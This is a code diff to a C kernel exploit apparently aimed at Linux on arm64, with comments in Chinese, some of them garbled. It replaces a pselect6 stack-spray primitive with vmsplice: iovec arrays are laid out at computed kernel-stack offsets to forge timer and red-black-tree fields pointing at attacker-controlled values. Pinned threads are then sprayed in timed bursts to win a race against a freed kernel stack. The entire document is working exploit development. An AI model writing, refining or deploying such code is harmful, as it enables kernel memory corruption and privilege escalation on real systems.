@@ -259,19 +259,31 @@ static void *killer(void *a)
     return NULL;
 }
 
-/* ---------------- 鐩栫珷锛歱select(128) ---------------- */
+/* ---------------- 盖章：vmsplice（iovstack @ T-0x1a0） ----------------
+ * el0_svc_common 0x30 + __arm64_sys_vmsplice 0x1e0, iovstack @ sp+0x70
+ *   T-0x188 pc       = iov[1].len      -> 0
+ *   T-0x180 rb_right = iov[2].base     -> g_val
+ *   T-0x178 rb_left  = iov[2].len      -> 0
+ *   T-0x170 expires  = iov[3].base     -> 1  (必须非 0)
+ *   T-0x168 head     = iov[3].len      -> g_fake
+ */
+static int g_vp[2] = { -1, -1 };
+static unsigned long g_val;             /* 要写的值 */
+
 static void *stamp_thread(void *a)
 {
-    static unsigned long zeros[2];
-    static unsigned long out[2], ex[2];
-    struct timespec t = { 0, 0 };
+    struct iovec iov[4];
     (void)a;
-    out[0] = (unsigned long)g_target;   /* rb_left  */
-    out[1] = 0;                         /* expires  */
-    ex[0] = (unsigned long)g_fake;      /* head     */
-    ex[1] = 0;
+    iov[0].iov_base = (void *)1;
+    iov[0].iov_len = 0;
+    iov[1].iov_base = (void *)0;
+    iov[1].iov_len = 0;                 /* pc = 0 */
+    iov[2].iov_base = (void *)g_val;    /* rb_right */
+    iov[2].iov_len = 0;                 /* rb_left = 0 */
+    iov[3].iov_base = (void *)1;        /* expires = 1 */
+    iov[3].iov_len = (size_t)g_fake;    /* head = T */
     pin_cpu(5);
-    syscall(SYS_pselect6, 128, zeros, out, ex, &t, NULL);
+    syscall(SYS_vmsplice, g_vp[1], iov, 4, 0);
     return NULL;
 }
 
@@ -333,7 +345,7 @@ int main(int argc, char **argv)
         g_ham = sh;
         g_ham_stop = 0;
     }
-    if (pipe(pfd) || pipe(p2c))
+    if (pipe(pfd) || pipe(p2c) || pipe(g_vp))
         return 2;
 
     struct sigaction sa;
@@ -389,6 +401,21 @@ int main(int argc, char **argv)
     if (write(p2c[1], &g, 1) != 1)
         logf_("G write failed\n");
 
+    /* 关键：盖章必须在子进程还活着（--execed 空转）期间进行，
+     * 否则 waitid 一返回 exit_group 已经把 stale node 擦掉了。 */
+    {
+        int n = 0;
+        for (int i = 0; i < 28; i++) {
+            pthread_t st;
+            if (pthread_create(&st, NULL, stamp_thread, NULL) == 0) {
+                pthread_detach(st);
+                n++;
+            }
+            usleep(18000);
+        }
+        logf_("live stamping: %d vmsplice threads\n", n);
+    }
+
     memset(&si, 0, sizeof(si));
     {
         int ms = 0;
@@ -417,7 +444,7 @@ int main(int argc, char **argv)
 
     /* 璧簡锛氱珛鍒诲弽澶嶇洊绔狅紙甯屾湜鏂扮嚎绋嬪鐢ㄥ埌 A 閲婃斁鐨勫唴鏍告爤锛夛紝鍚屾椂鐩?boot_id */
     logf_("stamping (30 threads) ...\n");
-    for (int i = 0; i < 30; i++) {
+    for (int i = 0; i < 3; i++) {
         pthread_t st;
         if (pthread_create(&st, NULL, stamp_thread, NULL) == 0)
             pthread_detach(st);
